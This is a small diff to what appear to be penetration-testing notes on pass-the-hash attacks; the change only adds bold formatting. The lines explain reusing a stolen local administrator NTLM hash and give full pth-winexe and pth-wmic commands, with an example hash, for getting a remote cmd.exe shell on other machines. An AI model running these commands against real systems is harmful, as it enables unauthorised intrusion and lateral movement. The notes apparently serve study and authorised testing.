@@ -29,7 +29,7 @@ NTLM/LM password hashes are not salted and remain static between sessions and co
 * We copy the local administrator NTLM hash of hacked machine
 * Use this discovered hash with a patched pth-winexe to gain a shell on a different machine
 * which has the same local administrator / password combination.
-* /usr/bin/pth-winexe
+* **/usr/bin/pth-winexe**
 
 pth in Kali
 * Ref: https://www.hacklikeapornstar.com/all-pth-techniques/
@@ -44,7 +44,7 @@ pth in Kali
 ### 3.1 Using pth
 RCE in cmd.exe
 * `pth-winexe -U WORKGROUP/Administrator%hash:hash //victim-ip cmd.exe`
-* Example: `pth-winexe -U WORKGROUP/Administrator%aad3b435b51404eeaad3b435b51404ee:C0F2E311D3F450A7FF2571BB59FBEDE5 //192.168.1.25 cmd.exe`
+* Example: **`pth-winexe -U WORKGROUP/Administrator%aad3b435b51404eeaad3b435b51404ee:C0F2E311D3F450A7FF2571BB59FBEDE5 //192.168.1.25 cmd.exe`**
 
 Other examples
 * `pth-wmic -U WORKGROUP/Administrator%aad3b435b51404eeaad3b435b51404ee:C0F2E311D3F450A7FF2571BB59FBEDE5 //192.168.1.25 "select Name from Win32_UserAccount"`
